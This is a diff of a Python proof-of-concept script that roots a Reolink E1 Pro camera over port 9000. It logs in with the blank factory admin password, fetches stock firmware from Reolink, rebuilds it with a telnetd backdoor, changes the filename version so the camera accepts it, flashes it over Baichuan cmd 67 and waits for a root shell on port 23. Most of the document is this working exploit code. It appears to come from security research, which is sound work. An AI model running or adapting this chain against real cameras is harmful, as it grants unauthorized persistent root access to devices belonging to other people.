@@ -1,31 +1,44 @@
 #!/usr/bin/env python3
 # /// script
 # requires-python = ">=3.10"
-# dependencies = ["pycryptodome"]
+# dependencies = ["pycryptodome", "requests"]
 # ///
 """Root a factory-fresh Reolink E1 Pro over port 9000 (Baichuan) only.
 
-  uv run root9000.py probe <camera-ip> [password]
-  uv run root9000.py root  <camera-ip> <pwn.pak> [password] [pak-filename]
+  uv run root9000.py probe <camera-ip>
+  uv run root9000.py root  <camera-ip> [stock.pak]
 
-Chain: legacy login -> nonce -> modern admin login (blank password on an
-uninitialized camera) -> cmd 67 firmware upload -> reboot -> port 23 root shell.
+`root` logs in as admin with the blank factory password, downloads the
+matching stock firmware from Reolink's download center (unless a stock.pak is
+given), rebuilds its app partition with the telnetd backdoor, and uploads it
+over Baichuan cmd 67. The camera flashes and reboots on its own.
+
 Protocol framing/crypto ported from starkillerOG/reolink_aio (MIT).
+Needs: mksquashfs, unsquashfs, ubinize (mtd-utils).
 """
 import hashlib
+import json
+import os
 import re
+import shutil
 import socket
 import struct
 import sys
+import tempfile
 import time
+import urllib.request
+import zipfile
 
 from Crypto.Cipher import AES
+
+sys.path.insert(0, os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "1-unsigned-firmware"))
+import root  # noqa: E402  (build helpers; needs mksquashfs/unsquashfs/ubinize)
 
 MAGIC = bytes.fromhex("f0debc0a")
 XML_KEY = [0x1F, 0x2D, 0x3C, 0x4B, 0x5A, 0x69, 0x78, 0xFF]
 AES_IV = b"0123456789abcdef"
 CHUNK = 32768
-DEFAULT_NAME = "IPC_NT1NA45MP.4419_8888888888.E1-Pro.5MP.WIFI18.PT.REOLINK.pak"
+REOLINK_API = "https://reolink.com/wp-json/reo-v2/download"
 
 LOGIN_XML = """<?xml version="1.0" encoding="UTF-8" ?>
 <body>
@@ -179,6 +192,44 @@ class Baichuan:
             if i % 50 == 0 or i == n - 1:
                 print(f"  chunk {i + 1}/{n}")
 
+
+def _open(url):
+    return urllib.request.urlopen(urllib.request.Request(url, headers={"User-Agent": "re0link-poc"}), timeout=30)
+
+
+def _strip(s):
+    return re.sub(r"[（(].*?[）)]", "", s).replace(" ", "")
+
+
+def download_stock_pak(hardware, model, dest_dir):
+    """Download the .pak matching this hardware/model from Reolink's download center."""
+    def get_json(url):
+        with _open(url) as r:
+            return json.load(r)
+
+    sel = get_json(f"{REOLINK_API}/hardware-version/selection-list?lang=en&country=US")
+    hw, mod = _strip(hardware), _strip(model)
+    hit = next(it for it in sel["items"]
+               if _strip(it["title"]) == hw and _strip(it["downloadProduct"]["title"]) == mod)
+    fw = get_json(f"{REOLINK_API}/firmware/?dlProductId={hit['downloadProduct']['id']}"
+                  f"&hardwareVersion={hit['id']}&lang=en")
+    url = fw["data"][0]["firmwares"][0]["url"]
+    print(f"firmware: {url}")
+    zpath = os.path.join(dest_dir, "stock.zip")
+    with _open(url) as r, open(zpath, "wb") as f:
+        shutil.copyfileobj(r, f)
+    with zipfile.ZipFile(zpath) as z:
+        pak_name = next(n for n in z.namelist() if n.endswith(".pak"))
+        return z.extract(pak_name, dest_dir)
+
+
+def pwn_name(stock):
+    """Bump the stock pak filename's version so the updater flashes it."""
+    parts = os.path.basename(stock).split(".")
+    parts[1] = root.NEWVER
+    return ".".join(parts)
+
+
 def wait_root(ip, timeout=240):
     end = time.time() + timeout
     while time.time() < end:
@@ -197,27 +248,35 @@ def wait_root(ip, timeout=240):
 
 
 def main():
+    if len(sys.argv) < 3:
+        raise SystemExit(__doc__)
     cmd, ip = sys.argv[1], sys.argv[2]
+    stock = sys.argv[3] if len(sys.argv) > 3 else None
+
     bc = Baichuan(ip)
     bc.connect()
     try:
+        bc.login("admin", "")
+        info = bc.send(80, enc_type="aes")
         if cmd == "probe":
-            password = sys.argv[3] if len(sys.argv) > 3 else ""
-            bc.login("admin", password)
-            print(bc.send(80, enc_type="aes"))
+            print(info)
             return
         if cmd != "root":
             raise SystemExit(__doc__)
-        pak = sys.argv[3]
-        password = sys.argv[4] if len(sys.argv) > 4 else ""
-        filename = sys.argv[5] if len(sys.argv) > 5 else DEFAULT_NAME
-        bc.login("admin", password)
-        print("login ok")
-        bc.upload_firmware(open(pak, "rb").read(), filename)
-        print("upload done; camera flashes and reboots on its own")
+
+        with tempfile.TemporaryDirectory(prefix="re0link_") as wd:
+            if stock is None:
+                stock = download_stock_pak(xml_value(info, "hardwareVersion"),
+                                           xml_value(info, "name"), wd)
+            pwn = os.path.join(wd, "pwn.pak")
+            root.build(stock, pwn)
+            print(f"uploading as {pwn_name(stock)}")
+            bc.upload_firmware(open(pwn, "rb").read(), pwn_name(stock))
     finally:
         bc.close()
+
     if cmd == "root":
+        print("upload done; camera flashes and reboots on its own")
         print("waiting for root shell on port 23...")
         print(wait_root(ip) or "no root shell yet")
 
